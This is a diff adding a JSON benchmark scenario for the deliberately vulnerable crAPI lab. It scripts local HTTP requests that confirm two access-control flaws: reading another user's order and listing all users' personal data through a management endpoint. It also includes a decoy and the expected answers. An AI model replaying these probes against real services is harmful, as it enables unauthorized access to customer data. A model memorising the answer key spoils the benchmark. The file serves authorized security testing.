@@ -1,0 +1,176 @@
+{
+  "schema": "qwm.bench.scenario.v1",
+  "name": "crapi",
+  "server": "external",
+  "target": {
+    "base_url": "http://127.0.0.1:18080",
+    "image": "crapi/crapi-identity:1.1.6-rc8",
+    "version": "1.1.6-rc8 (identity/community/workshop), postgres:14, mongo:4.4, mailhog:v1.0.1",
+    "accounts": {
+      "alice": {"user": "alice.bench@example.com", "password": "Passw0rd!"},
+      "bob": {"user": "bob.bench@example.com", "password": "Passw0rd!"}
+    },
+    "setup": [
+      "rootless podman: postgres:14 on 127.0.0.1:5432, mongo:4.4 on 127.0.0.1:27017, mailhog:v1.0.1 on 127.0.0.1:1025/8025",
+      "crapi-identity SERVER_PORT=18080, crapi-workshop SERVER_PORT=18000, crapi-community SERVER_PORT=18087 (see bench/README.md)"
+    ]
+  },
+  "brief": {
+    "name": "bench crapi",
+    "authorized_by": "qwm benchmark",
+    "authorization_ref": "bench/crapi",
+    "targets": ["127.0.0.1"],
+    "allow_active": true,
+    "rate_limit_rps": 20,
+    "max_requests": 200
+  },
+  "ground_truth": [
+    {
+      "id": "GT-1",
+      "title": "BOLA: Bob reads Alice's order",
+      "category": "idor",
+      "target": "http://127.0.0.1:18000/workshop/api/shop/orders/{order_id}",
+      "parameter": "order_id",
+      "cwe": "CWE-639",
+      "owasp": "API1:2023"
+    },
+    {
+      "id": "GT-2",
+      "title": "Excessive user data exposure via management endpoint",
+      "category": "broken-access-control",
+      "target": "http://127.0.0.1:18000/workshop/api/management/users/all",
+      "parameter": "",
+      "cwe": "CWE-200",
+      "owasp": "API3:2023"
+    }
+  ],
+  "decoys": [
+    {
+      "id": "D-1",
+      "kind": "header-mismatch",
+      "probe": {
+        "method": "GET",
+        "url": "http://127.0.0.1:18000/workshop/api/shop/products",
+        "headers": {"Authorization": "Bearer ${QWM_BENCH_CRAPI_BOB_TOKEN}"}
+      },
+      "attempt": {
+        "title": "Missing security header decoy",
+        "category": "decoy",
+        "target": "http://127.0.0.1:18000/workshop/api/shop/products",
+        "parameter": "",
+        "replay_check": {"status": 200, "headers": {"x-frame-options": "SAMEORIGIN"}}
+      }
+    }
+  ],
+  "steps": [
+    {
+      "op": "http",
+      "as": "signup_alice",
+      "method": "POST",
+      "url": "{base}/identity/api/auth/signup",
+      "headers": {"content-type": "application/json"},
+      "body": "{\"name\":\"Bench Alice\",\"email\":\"${QWM_BENCH_CRAPI_ALICE_USER}\",\"number\":\"5551234567\",\"password\":\"${QWM_BENCH_CRAPI_ALICE_PASS}\"}"
+    },
+    {
+      "op": "auth_fetch",
+      "as": "login_alice",
+      "name": "QWM_BENCH_CRAPI_ALICE_TOKEN",
+      "method": "POST",
+      "url": "{base}/identity/api/auth/login",
+      "headers": {"content-type": "application/json"},
+      "body": "{\"email\":\"${QWM_BENCH_CRAPI_ALICE_USER}\",\"password\":\"${QWM_BENCH_CRAPI_ALICE_PASS}\"}",
+      "json_field": "token"
+    },
+    {
+      "op": "http",
+      "as": "signup_bob",
+      "method": "POST",
+      "url": "{base}/identity/api/auth/signup",
+      "headers": {"content-type": "application/json"},
+      "body": "{\"name\":\"Bench Bob\",\"email\":\"${QWM_BENCH_CRAPI_BOB_USER}\",\"number\":\"5551234568\",\"password\":\"${QWM_BENCH_CRAPI_BOB_PASS}\"}"
+    },
+    {
+      "op": "auth_fetch",
+      "as": "login_bob",
+      "name": "QWM_BENCH_CRAPI_BOB_TOKEN",
+      "method": "POST",
+      "url": "{base}/identity/api/auth/login",
+      "headers": {"content-type": "application/json"},
+      "body": "{\"email\":\"${QWM_BENCH_CRAPI_BOB_USER}\",\"password\":\"${QWM_BENCH_CRAPI_BOB_PASS}\"}",
+      "json_field": "token"
+    },
+    {
+      "op": "http",
+      "as": "order_create",
+      "method": "POST",
+      "url": "http://127.0.0.1:18000/workshop/api/shop/orders",
+      "headers": {
+        "Authorization": "Bearer ${QWM_BENCH_CRAPI_ALICE_TOKEN}",
+        "content-type": "application/json"
+      },
+      "body": "{\"product_id\":1,\"quantity\":1}"
+    },
+    {
+      "op": "capture",
+      "from": "order_create",
+      "regex": "\"id\"\\s*:\\s*(\\d+)",
+      "env": "QWM_BENCH_CRAPI_ORDER_ID"
+    },
+    {
+      "op": "http",
+      "as": "bola_order",
+      "method": "GET",
+      "url": "http://127.0.0.1:18000/workshop/api/shop/orders/${QWM_BENCH_CRAPI_ORDER_ID}",
+      "headers": {"Authorization": "Bearer ${QWM_BENCH_CRAPI_BOB_TOKEN}"}
+    },
+    {
+      "op": "finding_add",
+      "key": "GT-1",
+      "title": "BOLA: Bob reads Alice's order",
+      "category": "idor",
+      "target": "http://127.0.0.1:18000/workshop/api/shop/orders/{order_id}",
+      "parameter": "order_id",
+      "severity": "high",
+      "cvss": {"score": 7.5, "vector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:N/A:N"},
+      "cwe": "CWE-639",
+      "owasp": "API1:2023",
+      "summary": "Bob's token reads an order created by Alice",
+      "impact": "unauthorized access to another customer's order",
+      "reproduction": "create an order as alice.bench@example.com, then GET /workshop/api/shop/orders/<id> as bob.bench@example.com",
+      "remediation": "enforce order ownership checks in the workshop service",
+      "evidence_ids": ["{bola_order.evidence_id}"],
+      "replay_check": {"status": 200, "body_contains": ["alice.bench@example.com"]}
+    },
+    {"op": "finding_replay", "key": "GT-1"},
+    {"op": "finding_confirm", "key": "GT-1"},
+    {
+      "op": "http",
+      "as": "users_all",
+      "method": "GET",
+      "url": "http://127.0.0.1:18000/workshop/api/management/users/all",
+      "headers": {"Authorization": "Bearer ${QWM_BENCH_CRAPI_BOB_TOKEN}"}
+    },
+    {
+      "op": "finding_add",
+      "key": "GT-2",
+      "title": "Excessive user data exposure via management endpoint",
+      "category": "broken-access-control",
+      "target": "http://127.0.0.1:18000/workshop/api/management/users/all",
+      "parameter": "",
+      "severity": "medium",
+      "cvss": {"score": 6.5, "vector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:N/A:N"},
+      "cwe": "CWE-200",
+      "owasp": "API3:2023",
+      "summary": "a regular user token lists all users' emails and phone numbers",
+      "impact": "customer PII disclosure across all accounts",
+      "reproduction": "GET /workshop/api/management/users/all with a regular user bearer token",
+      "remediation": "restrict the management endpoint to authorized staff roles and minimize returned fields",
+      "evidence_ids": ["{users_all.evidence_id}"],
+      "replay_check": {"status": 200, "body_contains": ["adam007@example.com"]}
+    },
+    {"op": "finding_replay", "key": "GT-2"},
+    {"op": "finding_confirm", "key": "GT-2"}
+  ],
+  "require": {"min_confirmed": 2},
+  "usage": {"model": null, "effort": null, "cost_usd": 0.0}
+}
